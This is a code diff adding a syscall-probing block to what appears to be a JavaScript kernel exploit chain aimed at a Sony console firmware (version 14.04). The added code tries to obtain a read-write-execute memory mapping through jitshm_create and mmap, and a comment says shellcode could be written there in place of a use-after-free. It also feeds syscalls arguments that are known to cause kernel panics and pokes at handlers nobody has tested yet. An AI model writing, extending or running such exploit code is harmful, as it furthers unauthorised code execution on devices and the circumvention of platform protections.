@@ -1178,6 +1178,52 @@ async function attempt(ctx, opts) {
     }
   }
 
+    // --- syscall surface probe (14.04: jitshm/blockpool/ipmimgr reachability) ---
+    // jitshm_create(533): kernel-sanctioned RWX allocator.
+    // If fd>=0 we can skip UAF entirely: write shellcode to the mmap'd region and call it.
+    if (is1404) {
+      const _jname = cstr("jit0");
+      let _jfd = sc(533, _jname.at, 0x10000, 0).i32;
+      say("[surf] jitshm_create(533) name='jit0' size=0x10000 flags=0 -> fd=" + _jfd + " e=" + host().errno());
+      if (_jfd < 0) {
+        _jfd = sc(533, 0, 0x10000, 0).i32;
+        say("[surf] jitshm_create(533) name=NULL fd=" + _jfd + " e=" + host().errno());
+      }
+      if (_jfd >= 0) {
+        // MAP_SHARED=1; PROT_READ|PROT_WRITE|PROT_EXEC=7
+        const _jm = sc(S.mmap, 0, 0x10000, 7, 1, _jfd, 0);
+        say("[surf] jitshm mmap va=0x" + (_jm.lo >>> 0).toString(16) + "_" + (_jm.hi >>> 0).toString(16) + " e=" + host().errno());
+        sc(S.close, _jfd);
+      }
+
+      // jitshm_alias(534): creates alias fd for existing jitshm (needs valid jfd first)
+      // Skipping if jfd failed.
+
+      // ipmimgr_call(622): 44 arg-dependent panic sites; 23KB op-switch; never swept.
+      // op=arg0; arg4=0x41 is a known switch arm; try op=0 for safe enumeration.
+      const _ipm0 = sc(622, 0, 0, 0, 0, 0).i32;
+      say("[surf] ipmimgr_call(622) op=0 -> ret=" + _ipm0 + " e=" + host().errno());
+      const _ipm1 = sc(622, 1, 0, 0, 0, 0).i32;
+      say("[surf] ipmimgr_call(622) op=1 -> ret=" + _ipm1 + " e=" + host().errno());
+
+      // physhm_open(629): handler confirmed reached (EFAULT in sweep).
+      // struct physhm_open_args.type >= 0xb triggers "wrong memory type: %d" panic.
+      // arg layout guessed: uap+0=type(u32), uap+8=size, uap+0x10=flags
+      const _pa = alloc(32);
+      wipe(_pa, 32);
+      _pa.dv.setUint32(0, 0xb, true);   // type = 0xb -> panic at bounds check
+      const _pr = sc(629, _pa.at, 0x10000, 0).i32;
+      say("[surf] physhm_open(629) type=0xb -> ret=" + _pr + " e=" + host().errno());
+
+      // blockpool_open(653): Sony DMEM block pool; never swept.
+      const _bpr = sc(653, 0, 0, 0).i32;
+      say("[surf] blockpool_open(653) -> ret=" + _bpr + " e=" + host().errno());
+
+      // query_memory_protection(547): virtual memory query; triggers dmem_vmo_get_type panic
+      const _qmp = sc(547, 0, 0, 0, 0).i32;
+      say("[surf] query_memory_protection(547) -> ret=" + _qmp + " e=" + host().errno());
+    }
+
 // --- APM pre-flight probe ---
   {
     const cloneFd0 = sc(S.open, cstr("/dev/dipsw").at, 0).i32;
